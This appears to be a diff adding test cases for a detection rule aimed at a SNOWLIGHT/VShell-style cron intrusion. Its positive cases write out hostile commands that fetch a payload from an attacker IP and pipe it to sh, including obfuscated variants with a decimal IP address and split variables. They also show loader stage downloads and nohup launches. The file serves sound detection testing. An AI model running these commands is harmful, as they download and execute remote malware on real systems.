@@ -1,0 +1,167 @@
+rule: snowlight-vshell-access-cluster-cron.yml
+cases:
+  - name: "cron shell running the RCEOK probe and the /slw pipe to sh"
+    expect: true
+    event:
+      Image: "/bin/sh"
+      CommandLine: "/bin/sh -c echo RCEOK $(id -u)@$(hostname) >/home/svcq7k2m9/public_html/.s.txt 2>&1; (curl -fsSL -m180 http://92.119.178.59:8988/slw||wget -T180 -q http://92.119.178.59:8988/slw)|sh >>/home/svcq7k2m9/public_html/.s.txt 2>&1; echo RC:$? >>/home/svcq7k2m9/public_html/.s.txt"
+      ParentImage: "/usr/sbin/crond"
+      ParentCommandLine: "/usr/sbin/crond -n"
+      User: "svcq7k2m9"
+  - name: "curl child of the cron shell fetching /slw"
+    expect: true
+    event:
+      Image: "/usr/bin/curl"
+      CommandLine: "curl -fsSL -m180 http://92.119.178.59:8988/slw"
+      ParentImage: "/bin/sh"
+      ParentCommandLine: "/bin/sh -c echo RCEOK $(id -u)@$(hostname) >/home/svcq7k2m9/public_html/.s.txt 2>&1; (curl -fsSL -m180 http://92.119.178.59:8988/slw||wget -T180 -q http://92.119.178.59:8988/slw)|sh >>/home/svcq7k2m9/public_html/.s.txt 2>&1; echo RC:$? >>/home/svcq7k2m9/public_html/.s.txt"
+      User: "svcq7k2m9"
+  - name: "busybox wget of /slw from a decimal-notation address"
+    expect: true
+    event:
+      Image: "/bin/busybox"
+      CommandLine: "busybox wget -qO- http://1551348283:8988/slw"
+      ParentImage: "/bin/sh"
+      ParentCommandLine: "/bin/sh -c busybox wget -qO- http://1551348283:8988/slw|sh"
+      User: "svcx81k2p"
+  - name: "curl child after the parent shell expanded split URL variables"
+    expect: true
+    event:
+      Image: "/usr/bin/curl"
+      CommandLine: "curl -fsSL http://92.119.178.59:8988/slw"
+      ParentImage: "/bin/sh"
+      ParentCommandLine: "/bin/sh -c h=92.119.178;p=8988;f=s\"l\"w;curl${IFS}-fsSL${IFS}http://$h.59:$p/$f|sh"
+      User: "svcx81k2p"
+  - name: "curl stage request for the architecture-specific loader saved as a19b30acws"
+    expect: true
+    event:
+      Image: "/usr/bin/curl"
+      CommandLine: "curl -fsSL -m180 92.119.178.59:8988/?h=92.119.178.59&p=8988&t=ws&a=l64&stage=true -o a19b30acws"
+      ParentImage: "/bin/sh"
+      ParentCommandLine: "sh"
+      User: "root"
+  - name: "curl stage request saving a loader under a different 8-hex name"
+    expect: true
+    event:
+      Image: "/usr/bin/curl"
+      CommandLine: "curl -fsSL -m180 203.0.113.9:8988/?h=203.0.113.9&p=8988&t=ws&a=l64&stage=true -o 9c1e47b2ws"
+      ParentImage: "/bin/sh"
+      ParentCommandLine: "sh"
+      User: "root"
+  - name: "wget /slt stage request saving a bare 8-hex tcp loader name"
+    expect: true
+    event:
+      Image: "/usr/bin/wget"
+      CommandLine: "wget -T180 -q 203.0.113.9:8988/?h=203.0.113.9&p=8988&t=tcp&a=a64&stage=true -O 5e2b9a11tcp"
+      ParentImage: "/bin/sh"
+      ParentCommandLine: "sh"
+      User: "root"
+  - name: "nohup launch of the a19b30acws loader"
+    expect: true
+    event:
+      Image: "/usr/bin/nohup"
+      CommandLine: "nohup /usr/bin/a19b30acws"
+      ParentImage: "/bin/sh"
+      ParentCommandLine: "sh"
+      User: "root"
+  - name: "python urllib fallback downloading the stage as a19b30acws"
+    expect: true
+    event:
+      Image: "/usr/bin/python2.7"
+      CommandLine: "python -c import urllib;urllib.urlretrieve(\"http://92.119.178.59:8988/?h=92.119.178.59&p=8988&t=ws&a=a64&stage=true\", \"a19b30acws\")"
+      ParentImage: "/bin/sh"
+      ParentCommandLine: "sh"
+      User: "svcq7k2m9"
+  - name: "administrator piping an HTTPS installer into sh"
+    expect: false
+    event:
+      Image: "/bin/sh"
+      CommandLine: "/bin/sh -c curl -fsSL https://get.docker.com | sh"
+      ParentImage: "/bin/bash"
+      ParentCommandLine: "-bash"
+      User: "root"
+  - name: "node debug chroot into /host"
+    expect: false
+    event:
+      Image: "/usr/sbin/chroot"
+      CommandLine: "chroot /host /bin/sh -c 'journalctl -u kubelet -n 100 --no-pager'"
+      ParentImage: "/bin/sh"
+      ParentCommandLine: "sh"
+      User: "root"
+  - name: "runc init re-executing from a memfd clone"
+    expect: false
+    event:
+      Image: "/memfd:runc_cloned:/proc/self/exe (deleted)"
+      CommandLine: "runc init"
+      ParentImage: "/usr/bin/runc"
+      ParentCommandLine: "runc --root /run/containerd/runc/k8s.io create --bundle /run/containerd/io.containerd.runtime.v2.task/k8s.io/abc123 abc123"
+      User: "root"
+  - name: "cPanel cron running a wp-cron curl"
+    expect: false
+    event:
+      Image: "/bin/sh"
+      CommandLine: "/bin/sh -c curl -fsS -m 180 'https://servicedesk-portal.ca/wp-cron.php?doing_wp_cron' >/dev/null 2>&1"
+      ParentImage: "/usr/sbin/crond"
+      ParentCommandLine: "/usr/sbin/crond -n"
+      User: "svcportal"
+  - name: "package postinstall writability touch"
+    expect: false
+    event:
+      Image: "/usr/bin/touch"
+      CommandLine: "touch /usr/local/bin/.write_test"
+      ParentImage: "/bin/sh"
+      ParentCommandLine: "/bin/sh /var/lib/dpkg/info/agent.postinst configure"
+      User: "root"
+  - name: "nohup of an ordinary build worker"
+    expect: false
+    event:
+      Image: "/usr/bin/nohup"
+      CommandLine: "nohup /tmp/build/worker --config /tmp/build/worker.yaml"
+      ParentImage: "/bin/bash"
+      ParentCommandLine: "-bash"
+      User: "dev"
+  - name: "curl of a file whose name only begins with slw"
+    expect: false
+    event:
+      Image: "/usr/bin/curl"
+      CommandLine: "curl -fsSL https://downloads.example.com/slw.tar.gz -o /tmp/slw.tar.gz"
+      ParentImage: "/bin/bash"
+      ParentCommandLine: "-bash"
+      User: "dev"
+  - name: "wget of a path that only begins with slwpkg"
+    expect: false
+    event:
+      Image: "/usr/bin/wget"
+      CommandLine: "wget -q https://repo.example.org/slwpkg/index.html"
+      ParentImage: "/bin/bash"
+      ParentCommandLine: "-bash"
+      User: "dev"
+  - name: "ls of files with hex names that do not match the loader pattern"
+    expect: false
+    event:
+      Image: "/usr/bin/ls"
+      CommandLine: "ls -l /var/cache/deadbeef.ws /var/log/0a1b2c3d4e5f"
+      ParentImage: "/bin/bash"
+      ParentCommandLine: "-bash"
+      User: "dev"
+  - name: "wget fetch of the /slt TCP selector piped to sh"
+    expect: true
+    event:
+      Image: "/bin/sh"
+      CommandLine: "/bin/sh -c (wget -qO- http://203.0.113.9:8988/slt||curl -fsSL http://203.0.113.9:8988/slt)|sh"
+      ParentImage: "/usr/sbin/crond"
+      ParentCommandLine: "/usr/sbin/crond -n"
+  - name: "launch of a loader named with another 8-hex prefix, followed by redirection"
+    expect: true
+    event:
+      Image: "/usr/bin/nohup"
+      CommandLine: "nohup /usr/libexec/9c1e47b2ws >/dev/null 2>&1"
+      ParentImage: "/bin/sh"
+      ParentCommandLine: "sh"
+  - name: "curl of a path that only ends in slt-like text"
+    expect: false
+    event:
+      Image: "/usr/bin/curl"
+      CommandLine: "curl -fsSL https://downloads.example.com/slt-1.4.tar.gz -o /tmp/slt.tar.gz"
+      ParentImage: "/bin/bash"
+      ParentCommandLine: "-bash"
